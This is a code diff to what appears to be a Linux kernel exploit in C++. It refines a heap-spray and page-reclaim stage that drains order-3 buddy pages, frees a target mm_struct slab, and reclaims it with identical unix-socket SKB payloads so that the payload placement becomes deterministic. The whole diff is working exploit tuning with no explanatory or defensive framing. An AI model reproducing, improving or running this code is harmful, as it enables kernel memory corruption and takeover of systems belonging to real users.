@@ -67,11 +67,13 @@ namespace {
      * ~26 transitions, enough to guarantee a drain that includes the target
      * slab before the leak memfd is closed. */
     constexpr size_t kSpraySlabs = 16;
-    /* Reclaim a large run of order-3 pages from the buddy allocator.  The
-     * freshly discarded mm_struct slab can otherwise sit behind other order-3
-     * frees, or have coalesced into a higher-order block; filling many
-     * identical SKBs makes the target page's payload deterministic again. */
-    constexpr size_t kReclaimMsgsTarget = 1400;
+    /* Reclaim order-3 pages from the buddy allocator.  First exhaust the
+     * existing order-3+ free blocks *before* freeing the target slab, so the
+     * target page cannot merge with a free buddy and lands at the head of the
+     * order-3 list.  Then free the target and allocate a small post-free burst
+     * of identical payload SKBs to capture it deterministically. */
+    constexpr size_t kReclaimPrefillMsgsTarget = 2048;
+    constexpr size_t kReclaimMsgsTarget = 256;
     constexpr size_t kReclaimSocketPairs = 32;
     /* A 0x8e80-byte unix stream message is split into exactly one skb with a
      * 3712-byte kmalloc-4k linear head and a single order-3 frag
@@ -346,7 +348,7 @@ namespace {
             for (size_t i = 0; i < senders.size(); i++) {
                 int32_t sv[2] = {-1, -1};
                 if (socketpair(AF_UNIX, SOCK_STREAM, 0, sv) != 0) return;
-                int32_t sndbuf = 1 << 20;
+                int32_t sndbuf = 4 << 20;
                 (void) setsockopt(sv[0], SOL_SOCKET, SO_SNDBUF, &sndbuf, sizeof(sndbuf));
                 for (int32_t j = 0; j < 2; j++) {
                     const int32_t fl = fcntl(sv[j], F_GETFL, 0);
@@ -386,9 +388,9 @@ namespace {
             }
         };
         /* 4K SKB linear heads: one object per socket per round keeps each
-         * 8-object slab pinned by half the peers.  Free 1440 heads for the
-         * 1400-message reclaim burst (plus margin). */
-        warm_group(3712, 360, 1);
+         * 8-object slab pinned by half the peers.  Free 2400 heads and skbs
+         * for the 2048 prefill + 256 post-free reclaim messages (plus margin). */
+        warm_group(3712, 600, 1);
     }
 
     void create_reclaim_pool() {
@@ -922,27 +924,49 @@ namespace {
         close(shaping[0]);
         close(shaping[1]);
         for (int32_t i = 0; i < 4; i++) sched_yield();
+
+        std::vector<int32_t> reclaim_fds;
+        if (g_heap.reclaim_fd[0] >= 0) reclaim_fds.push_back(g_heap.reclaim_fd[0]);
+        for (int32_t fd : g_heap.reclaim_senders) {
+            if (fd >= 0) reclaim_fds.push_back(fd);
+        }
+        auto send_reclaim_burst = [&](size_t target) -> size_t {
+            if (reclaim_fds.empty()) return 0;
+            std::vector<unsigned char> active(reclaim_fds.size(), 1);
+            size_t count = 0;
+            bool progress = true;
+            while (count < target && progress) {
+                progress = false;
+                for (size_t i = 0; i < reclaim_fds.size() && count < target; i++) {
+                    if (!active[i]) continue;
+                    errno = 0;
+                    const ssize_t sent = sendmsg(reclaim_fds[i], &msg, MSG_DONTWAIT);
+                    if (sent == static_cast<ssize_t>(kReclaimMessageBytes)) {
+                        count++;
+                        progress = true;
+                    } else {
+                        active[i] = 0;
+                    }
+                }
+            }
+            return count;
+        };
+
+        /* Drain existing high-order blocks while the target slab is still
+         * pinned by leak_memfd. */
+        const size_t prefilled = send_reclaim_burst(kReclaimPrefillMsgsTarget);
+        if (prefilled < kReclaimPrefillMsgsTarget) {
+            pr_warning("[select-spray] reclaim prefill=%zu/%zu\n",
+                       prefilled, kReclaimPrefillMsgsTarget);
+        }
         if (g_heap.leak_memfd >= 0) {
             close(g_heap.leak_memfd);
             g_heap.leak_memfd = -1;
         }
-        size_t reclaim_count = 0;
-        auto send_reclaim_on = [&](int32_t fd) {
-            for (int32_t k = 0; k < 64 && reclaim_count < kReclaimMsgsTarget; k++) {
-                errno = 0;
-                const ssize_t sent = sendmsg(fd, &msg, MSG_DONTWAIT);
-                if (sent <= 0) break;
-                reclaim_count++;
-            }
-        };
-        if (g_heap.reclaim_fd[0] >= 0) send_reclaim_on(g_heap.reclaim_fd[0]);
-        for (int32_t fd : g_heap.reclaim_senders) {
-            if (reclaim_count >= kReclaimMsgsTarget) break;
-            send_reclaim_on(fd);
-        }
-        if (reclaim_count < kReclaimMsgsTarget) {
+        const size_t reclaimed = send_reclaim_burst(kReclaimMsgsTarget);
+        if (reclaimed < kReclaimMsgsTarget) {
             pr_warning("[select-spray] reclaim messages=%zu/%zu\n",
-                       reclaim_count, kReclaimMsgsTarget);
+                       reclaimed, kReclaimMsgsTarget);
         }
         pr_info("[select-spray] payload ready base=0x%zx +%lldms\n", base, elapsed_ms());
 
